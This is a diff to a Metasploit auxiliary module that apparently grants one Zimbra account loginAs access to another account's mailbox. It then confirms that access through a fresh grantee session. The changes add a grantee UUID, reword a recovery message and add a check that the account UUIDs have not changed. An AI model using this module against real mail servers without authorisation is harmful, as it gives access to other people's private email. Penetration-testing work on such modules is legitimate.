@@ -150,7 +150,7 @@ class MetasploitModule < Msf::Auxiliary
       fail_with(Failure::BadConfig, "A previous loginAs grant is indeterminate; obtain server-side evidence that the original request finished before using a fresh module instance for recovery. Recovery receipt: #{@created_grant[:receipt]}")
     end
     if @created_grant && action.name != 'REVOKE'
-      fail_with(Failure::BadConfig, "A previous loginAs grant requires explicit recovery before another action can run; select REVOKE for the recorded target and accounts. Recovery receipt: #{@created_grant[:receipt]}")
+      fail_with(Failure::BadConfig, "A previous loginAs grant requires explicit recovery before another action can run; inspect the recorded target and account UUIDs, then use a fresh module instance with ACTION REVOKE if removal is intended. Recovery receipt: #{@created_grant[:receipt]}")
     end
     case action.name
     when 'GRANT'
@@ -271,6 +271,7 @@ class MetasploitModule < Msf::Auxiliary
       victim: victim[:name],
       victim_uuid: victim[:id],
       grantee: grantee[:name],
+      grantee_uuid: grantee[:id],
       version: grantee[:version]
     }
   end
@@ -314,6 +315,9 @@ class MetasploitModule < Msf::Auxiliary
     if zimbra_xml_string(datastore['PASSWORD']).present?
       delegated = prepare_grantee_context
       fail_for_context!(delegated, 'authenticate the grantee after the grant') unless delegated[:status] == :success
+      unless delegated[:victim_uuid]&.casecmp?(context[:victim_uuid]) && delegated[:grantee_uuid]&.casecmp?(context[:grantee_uuid])
+        fail_with(Failure::UnexpectedReply, 'The account UUIDs changed before fresh-session verification; delegated access to the granted mailbox was not demonstrated')
+      end
       access = delegated_search(delegated, limit: 1)
       fail_for_context!(access, 'verify delegated mailbox access') unless access[:status] == :success
       proof = "#{proof}; fresh grantee session accessed the owner mailbox"
